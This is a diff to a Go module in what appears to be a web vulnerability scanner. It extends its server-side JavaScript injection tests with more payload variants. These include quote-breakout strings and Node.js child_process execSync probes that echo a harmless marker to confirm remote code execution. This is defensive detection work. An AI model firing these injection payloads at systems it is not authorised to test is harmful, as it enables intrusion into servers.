@@ -39,41 +39,55 @@ func (r *Runner) runSSJS(ctx context.Context, target ScanTarget) []ModuleFinding
 
 	var out []ModuleFinding
 
-	// Test 1: Arithmetic & Global Object Evaluation
-	evalPayload := "res.end((7777*7777).toString())"
-	evalRR, err := r.probe(ctx, target, evalPayload)
-	if err == nil && evalRR.Response.StatusCode == 200 && strings.Contains(evalRR.Response.Body, "60481729") {
-		signal := "ssjs_eval_arithmetic"
-		p := defaultPayload("server_side_js_injection", signal, evalPayload, signal)
-		f := r.verifyAndBuildWithCandidate(ctx, "server_side_js_injection", target, p, baseline, evalRR,
-			signal, false, false, "", "", func(candidate *verification.Candidate) {
-				candidate.RequestedProofType = verification.ProofContentEvidence
-			})
-		if f != nil {
-			f.Severity = "critical"
-			f.Title = "Server-Side JavaScript (Node.js) Code Execution"
-			f.Description = fmt.Sprintf("Server-side JavaScript injection confirmed on parameter '%s' via arbitrary arithmetic code evaluation.", target.Parameter)
-			r.recordFinding(ctx, &out, f, "server_side_js_injection", signal)
-			return out
+	// Test 1: Arithmetic & Global Object Evaluation across handler and eval() contexts
+	for _, evalPayload := range []string{
+		"res.end((7777*7777).toString())",
+		"(7777*7777).toString()",
+		"7777*7777",
+		"';res.end((7777*7777).toString())//",
+		"\";res.end((7777*7777).toString())//",
+		"';(7777*7777)//",
+	} {
+		evalRR, err := r.probe(ctx, target, evalPayload)
+		if err == nil && evalRR.Response.StatusCode == 200 && strings.Contains(evalRR.Response.Body, "60481729") {
+			signal := "ssjs_eval_arithmetic"
+			p := defaultPayload("server_side_js_injection", signal, evalPayload, signal)
+			f := r.verifyAndBuildWithCandidate(ctx, "server_side_js_injection", target, p, baseline, evalRR,
+				signal, false, false, "", "", func(candidate *verification.Candidate) {
+					candidate.RequestedProofType = verification.ProofContentEvidence
+				})
+			if f != nil {
+				f.Severity = "critical"
+				f.Title = "Server-Side JavaScript (Node.js) Code Execution"
+				f.Description = fmt.Sprintf("Server-side JavaScript injection confirmed on parameter '%s' via arbitrary arithmetic code evaluation.", target.Parameter)
+				r.recordFinding(ctx, &out, f, "server_side_js_injection", signal)
+				return out
+			}
 		}
 	}
 
-	// Test 2: Node.js global process/require execution
-	processPayload := "global.process.mainModule.require('child_process').execSync('echo akcassjs'+'marker')"
-	procRR, pErr := r.probe(ctx, target, processPayload)
-	if pErr == nil && procRR.Response.StatusCode == 200 && strings.Contains(procRR.Response.Body, "akcassjsmarker") {
-		signal := "ssjs_child_process_exec"
-		p := defaultPayload("server_side_js_injection", signal, processPayload, signal)
-		f := r.verifyAndBuildWithCandidate(ctx, "server_side_js_injection", target, p, baseline, procRR,
-			signal, false, false, "", "", func(candidate *verification.Candidate) {
-				candidate.RequestedProofType = verification.ProofContentEvidence
-			})
-		if f != nil {
-			f.Severity = "critical"
-			f.Title = "Server-Side JavaScript (Node.js) RCE via child_process"
-			f.Description = fmt.Sprintf("Arbitrary shell command execution confirmed on parameter '%s' via Node.js require('child_process').execSync.", target.Parameter)
-			r.recordFinding(ctx, &out, f, "server_side_js_injection", signal)
-			return out
+	// Test 2: Node.js global process/require execution variants
+	for _, processPayload := range []string{
+		"global.process.mainModule.require('child_process').execSync('echo akcassjs'+'marker')",
+		"process.mainModule.require('child_process').execSync('echo akcassjs'+'marker').toString()",
+		"require('child_process').execSync('echo akcassjs'+'marker').toString()",
+		"';global.process.mainModule.require('child_process').execSync('echo akcassjs'+'marker')//",
+	} {
+		procRR, pErr := r.probe(ctx, target, processPayload)
+		if pErr == nil && procRR.Response.StatusCode == 200 && strings.Contains(procRR.Response.Body, "akcassjsmarker") {
+			signal := "ssjs_child_process_exec"
+			p := defaultPayload("server_side_js_injection", signal, processPayload, signal)
+			f := r.verifyAndBuildWithCandidate(ctx, "server_side_js_injection", target, p, baseline, procRR,
+				signal, false, false, "", "", func(candidate *verification.Candidate) {
+					candidate.RequestedProofType = verification.ProofContentEvidence
+				})
+			if f != nil {
+				f.Severity = "critical"
+				f.Title = "Server-Side JavaScript (Node.js) RCE via child_process"
+				f.Description = fmt.Sprintf("Arbitrary shell command execution confirmed on parameter '%s' via Node.js require('child_process').execSync.", target.Parameter)
+				r.recordFinding(ctx, &out, f, "server_side_js_injection", signal)
+				return out
+			}
 		}
 	}
 
